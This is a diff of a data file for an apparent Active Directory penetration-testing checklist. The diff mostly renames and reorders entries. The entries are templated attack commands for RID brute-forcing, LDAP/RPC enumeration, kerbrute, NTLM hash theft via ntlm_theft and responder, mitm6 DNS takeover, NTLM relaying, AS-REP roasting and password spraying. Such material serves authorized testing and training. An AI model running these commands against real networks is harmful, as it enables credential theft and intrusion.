@@ -19,64 +19,19 @@ nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
         chapter: "2. AD status : no users, no passwords",
         checks: [
             {
-                title: "ridenum.py - RID cycling",
+                title: "SMB - RID bruteforce (ridenum.py, nxc)",
                 description: "Utilize ridenum.py to enumerate users in the Active Directory by cycling through Relative Identifiers (RIDs).",
-                code: `# 1. Enumerate user accounts from a domain
+                code: `# 1. enumerate users with ridenumpy
 ridenum.py {{RHOST}} 500 50000
+ridenum.py {{RHOST}} 500 5000 Guest ''
 
-# 2. With guest account
-ridenum.py {{RHOST}} 500 5000 Guest ''`,
+# 2. with nxc
+nxc smb 192.168.1.0/24 -u '' -p '' --rid-brute
+nxc smb 192.168.1.0/24 -u 'Guest' -p '' --rid-brute`,
                 code_language: bash,
             },
             {
-                title: "ldapsearch - Anonymous LDAP enumeration",
-                description: "Utilize ldapsearch to perform anonymous LDAP queries against the Active Directory to gather information about users, groups, and other directory objects.",
-                code: `# 1. use ldapsearch to get the base namingcontext of the host
-ldapsearch -H ldap://{{RHOST}} -x -s base namingContexts
-
-# 2. retrieve all information based on the base namingcontext
-ldapsearch -H ldap://{{RHOST}} -x -b "DC={{DOMAIN}},DC={{ROOTDNS}}"
-
-# in case you have a match, search for the following terms:
-- description
-- info
-- pwd
-- the domain name itself
-- default
-- legacy
-- vault
-- password   
-`,
-                code_language: bash,
-            },
-            {
-                title: "rpcclient - Anonymous RPC enumeration",
-                description: "Utilize rpcclient to connect to the target system and enumerate users, groups and more.",
-                code: `# 1. utilize rpcclient with a null authentication session
-rpcclient -U '' -N {{RHOST}}
-
-# 2. connect to a host with a guest account and no password
-rpcclient -U 'guest' -N {{RHOST}}
-
-##### Once connected, you can use the following commands (mose useful for AD enumeration)
-# enumdomgroups - Enumerate domain groups
-# enumdomusers - Enumerate domain users
-rpcclient $> enumdomusers
-        user:[Administrator] rid:[0x1f4]
-        user:[Guest] rid:[0x1f5]
-        ....
-        user:[G.Goldberg] rid:[0x458]
-
-# queryuser - Query information about a specific user by its RID (0x458 = 1112)
-rpcclient $> queryuser 0x458
-        User Name   :   G.Goldberg
-        Full Name   :
-        Home Drive  :
-        ....`,
-                code_language: bash,
-            },
-            {
-                title: "nxc - Anonymous SMB enumeration",
+                title: "SMB - Anonymous SMB enumeration (nxc)",
                 description: "Utilize nxc to connect to SMB shares on the target system and enumerate available shares and their contents.",
                 code: `# 1. try listing the shares with an null authentication session
 nxc smb {{RHOST}} -u '' -p '' --shares
@@ -87,35 +42,7 @@ nxc smb {{RHOST}} -u 'guest' -p '' --shares
                 code_language: bash,
             },
             {
-                title: "kerbrute - Kerberos username enumeration",
-                description: "Utilize kerbrute to perform a brute-force attack on valid usernames via Kerberos pre-authentication.",
-                code: `# 1A. brute-force valid usernames via Kerberos pre-authentication
-kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} /usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt
-
-# 1B. names wordlist
-kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} /usr/share/wordlists/seclists/Usernames/Names/names.txt
-
-# 2. (only if a website is up) generate a list of usernames based on the content of the target website (if accessible) with cewl
-cewl --output cewl-usernames.txt --depth 5 --min-word-length 2 http://{{RHOST}}
-
-# then run kerbrute again with the generated list
-kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} cewl-usernames.txt
-
-# 3. (only if you can find some users first and lastname) Generate a list of potential usernames based on first and last names
-# 3A. navigate to https://github.com/0xKirito/ADUserGen - see the repository and clone it
-git clone https://github.com/0xKirito/ADUserGen
-
-# 3B. prepare your userlist, e.g. a list of usernames per line as follows:
-# first_name last_name
-# first_name_2 last_name_2
-
-# 3C. run the ADUserGen script to generate usernames
-python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
-`,
-                code_language: bash,
-            },
-            {
-                title: "ntlm_theft - NTLMv2 hash theft via writable share",
+                title: "SMB - NTLMv2 hash theft via writable share (ntlm_theft + responder)",
                 description: "Utilize ntlm_theft to generate multiple payloads and upload them to a writable SMB share for NTLMv2 hash theft.",
                 code: `# 1. generate multiple payloads with ntlm_theft
 python3 ntlm_theft.py -g all -s {{LHOST}} -f malicious
@@ -138,55 +65,7 @@ responder -I {{NIC}} -A -v
                 code_language: bash,
             },
             {
-                title: "mitm6 - IPv6 DNS takeover + NTLM relay",
-                description: "Utilize mitm6 with ntlmrelayx to perform an IPv6 DNS takeover attack in an Active Directory environment.",
-                code_language: bash,
-                code: `##### REQUIREMENTS:
-# this can be ran if your machine is part of the internal AD network
-# it won't work if the AD environment is not using IPv6
-
-##### USE THIS TECHNIQUE ONLY IN STINTS OF MAX 10 MINUTES #####
-
-##### REFERENCE:
-# https://github.com/dirkjanm/mitm6
-
-##### START EXPLOITATION
-
-# Step 1: run the following command on shell 1
-# This command relays captured NTLMv2 credentials over IPv6 to an LDAPS server (often the DC), pretending to be part of the domain testfakepad.{{DOMAIN}}.{{ROOTDNS}}, and stores any looted data in the 'loot' folder.
-ntlmrelayx.py -6 -t ldaps://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
-
-# Step 2. run the following command on shell 2
-mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
-
-# Step 3. if both commands are running, reboot a workstation of the active directory domain, you will shortly after see a result
-...
-
-##### END EXPLOITATION`
-            },
-            {
-                title: "responder - LLMNR/NBT-NS poisoning",
-                description: "Use 'responder' to perform LLMNR poisoning in an Active Directory environment.",
-                code_language: bash,
-                code: `##### REQUIREMENTS:
-# this can be ran if your machine is part of the internal AD network
-# it won't work if LLMNR and NBT-NS is disabled in the network
-
-##### REFERENCE:
-# https://tcm-sec.com/llmnr-poisoning-and-how-to-prevent-it/
-
-##### START EXPLOITATION
-
-# Step 1: setup responder to capture the hashes (make sure SMB and HTTP are disabled in responder.conf)
-responder -I {{NIC}} -Pv
-
-# Step 2: generate traffic, by navigating to a share that does not exist from 1 of the workstations
-...
-
-##### END EXPLOITATION`
-            },
-            {
-                title: "ntlmrelayx - SMB relay attack",
+                title: "SMB - SMB relay attack (responder + ntlmrelayx)",
                 description: "Use 'ntlmrelayx' with responder to perform SMB relay attacks in an Active Directory environment & capture hashes.",
                 code_language: bash,
                 code: `##### REQUIREMENTS:
@@ -222,7 +101,7 @@ sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell 
 ##### END EXPLOITATION`
             },
             {
-                title: "ntlmrelayx - smb relay (with coerce/ coercion)",
+                title: "SMB - smb relay (with coerce/ coercion - ntlmrelayx)",
                 description: "Use 'ntlmrelayx' with nxc coerce_plus module to perform SMB relay attacks in an Active Directory environment.",
                 code_language: bash,
                 code: `##### DESCRIPTION
@@ -263,24 +142,147 @@ nxc smb {{target_hostname}} --use-kcache
 psexec.py -k {{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}
 
 ##### END EXPLOITATION`
-            }
+            },
+            {
+                title: "LDAP - Anonymous LDAP enumeration (ldapsearch)",
+                description: "Utilize ldapsearch to perform anonymous LDAP queries against the Active Directory to gather information about users, groups, and other directory objects.",
+                code: `# 1. use ldapsearch to get the base namingcontext of the host
+ldapsearch -H ldap://{{RHOST}} -x -s base namingContexts
+
+# 2. retrieve all information based on the base namingcontext
+ldapsearch -H ldap://{{RHOST}} -x -b "DC={{DOMAIN}},DC={{ROOTDNS}}"
+
+# in case you have a match, search for the following terms:
+- description
+- info
+- pwd
+- the domain name itself
+- default
+- legacy
+- vault
+- password   
+`,
+                code_language: bash,
+            },
+            {
+                title: "RPC - Anonymous RPC enumeration (rpcclient)",
+                description: "Utilize rpcclient to connect to the target system and enumerate users, groups and more.",
+                code: `# 1. utilize rpcclient with a null authentication session
+rpcclient -U '' -N {{RHOST}}
+
+# 2. connect to a host with a guest account and no password
+rpcclient -U 'guest' -N {{RHOST}}
+
+##### Once connected, you can use the following commands (mose useful for AD enumeration)
+# enumdomgroups - Enumerate domain groups
+# enumdomusers - Enumerate domain users
+rpcclient $> enumdomusers
+        user:[Administrator] rid:[0x1f4]
+        user:[Guest] rid:[0x1f5]
+        ....
+        user:[G.Goldberg] rid:[0x458]
+
+# queryuser - Query information about a specific user by its RID (0x458 = 1112)
+rpcclient $> queryuser 0x458
+        User Name   :   G.Goldberg
+        Full Name   :
+        Home Drive  :
+        ....`,
+                code_language: bash,
+            },
+            {
+                title: "Kerberos - Kerberos username enumeration (kerbrute)",
+                description: "Utilize kerbrute to perform a brute-force attack on valid usernames via Kerberos pre-authentication.",
+                code: `# 1A. brute-force valid usernames via Kerberos pre-authentication
+kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} /usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt
+
+# 1B. names wordlist
+kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} /usr/share/wordlists/seclists/Usernames/Names/names.txt
+
+# 2. (only if a website is up) generate a list of usernames based on the content of the target website (if accessible) with cewl
+cewl --output cewl-usernames.txt --depth 5 --min-word-length 2 http://{{RHOST}}
+
+# then run kerbrute again with the generated list
+kerbrute userenum --domain '{{DOMAIN}}'.'{{ROOTDNS}}' --dc {{RHOST}} cewl-usernames.txt
+
+# 3. (only if you can find some users first and lastname) Generate a list of potential usernames based on first and last names
+# 3A. navigate to https://github.com/0xKirito/ADUserGen - see the repository and clone it
+git clone https://github.com/0xKirito/ADUserGen
+
+# 3B. prepare your userlist, e.g. a list of usernames per line as follows:
+# first_name last_name
+# first_name_2 last_name_2
+
+# 3C. run the ADUserGen script to generate usernames
+python3 ADUserGen/AD_usernames_generator.py -u users.txt -o possible_users.txt
+`,
+                code_language: bash,
+            },
+            {
+                title: "DNS - IPv6 DNS takeover (mitm6 + ntlmrelayx)",
+                description: "Utilize mitm6 with ntlmrelayx to perform an IPv6 DNS takeover attack in an Active Directory environment.",
+                code_language: bash,
+                code: `##### REQUIREMENTS:
+# this can be ran if your machine is part of the internal AD network
+# it won't work if the AD environment is not using IPv6
+
+##### USE THIS TECHNIQUE ONLY IN STINTS OF MAX 10 MINUTES #####
+
+##### REFERENCE:
+# https://github.com/dirkjanm/mitm6
+
+##### START EXPLOITATION
+
+# Step 1: run the following command on shell 1
+# This command relays captured NTLMv2 credentials over IPv6 to an LDAPS server (often the DC), pretending to be part of the domain testfakepad.{{DOMAIN}}.{{ROOTDNS}}, and stores any looted data in the 'loot' folder.
+ntlmrelayx.py -6 -t ldaps://{{RHOST}} -wh 'testfakepad'.'{{DOMAIN}}'.'{{ROOTDNS}}' -l loot
+
+# Step 2. run the following command on shell 2
+mitm6 -d '{{DOMAIN}}'.'{{ROOTDNS}}'
+
+# Step 3. if both commands are running, reboot a workstation of the active directory domain, you will shortly after see a result
+...
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "LLMNR - LLMNR poisoning (responder)",
+                description: "Use 'responder' to perform LLMNR poisoning in an Active Directory environment.",
+                code_language: bash,
+                code: `##### REQUIREMENTS:
+# this can be ran if your machine is part of the internal AD network
+# it won't work if LLMNR and NBT-NS is disabled in the network
+
+##### REFERENCE:
+# https://tcm-sec.com/llmnr-poisoning-and-how-to-prevent-it/
+
+##### START EXPLOITATION
+
+# Step 1: setup responder to capture the hashes (make sure SMB and HTTP are disabled in responder.conf)
+responder -I {{NIC}} -Pv
+
+# Step 2: generate traffic, by navigating to a share that does not exist from 1 of the workstations
+...
+
+##### END EXPLOITATION`
+            },
         ]
     },
     {
         chapter: "3. AD status : valid users, no passwords",
         checks: [
             {
-                title: "GetNPUsers.py - AS-REP roasting",
+                title: "Kerberos - AS-REP roasting (GetNPUsers.py, nxc)",
                 description: "Utilize Impacket's GetNPUsers.py to request AS-REP responses for users that do not require pre-authentication, allowing for offline password cracking.",
                 code: `# 1. Retrieve all - AS-REP roastable accounts from the domain in hashcat format (domain users samaccount names in users.txt)
 GetNPUsers.py '{{DOMAIN}}'.'{{ROOTDNS}}'/ -usersfile users.txt -format hashcat -outputfile hashes.asreproast
 
-# 2. utilizing nxc
+# 2. Utilizing nxc
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --asreproast asreproast.txt`,
                 code_language: bash,
             },
             {
-                title: "nxc - password spraying (common passwords)",
+                title: "SMB - password spraying (common passwords)",
                 description: "Utilize nxc to perform password spraying attacks against SMB shares on the target system using a list of common passwords.",
                 code: `###### FIRST CHECK THE LOCKOUT POLICY! #####
 # 1. password spray with a list of common passwords against a list of users
@@ -300,7 +302,7 @@ nxc smb {{RHOST}} -u users.txt -p users-uppercase.txt
                 code_language: bash,
             },
             {
-                title: "nxc - Password spraying (cewl, keywords & seasons)",
+                title: "SMB - Password spraying (cewl, keywords & seasons)",
                 description: "Utilize nxc to perform password spraying attacks against SMB shares on the target system using a list of generated passwords based on keywords.",
                 code: `###### FIRST CHECK THE LOCKOUT POLICY! #####
 # 1. generate a list of keywords based on the content of the target website (if accessible) with cewl
@@ -340,7 +342,7 @@ nxc smb {{RHOST}} -u users.txt -p kw_seasons.txt`,
         chapter: "4. AD status : valid low-priviliged user",
         checks: [
             {
-                title: "bloodhound-python - AD graph collection",
+                title: "bloodhound-python & nxc ldap",
                 description: "Gather information about the Active Directory environment using bloodhound-python and visualize it with bloodhound-ce.",
                 code: `# 1. OPTION 1: bloodhound ingestor bloodhound-python (bloodhound-ce)
 bloodhound-python -v -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -dc '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -ns {{NAMESERVER}} -c All
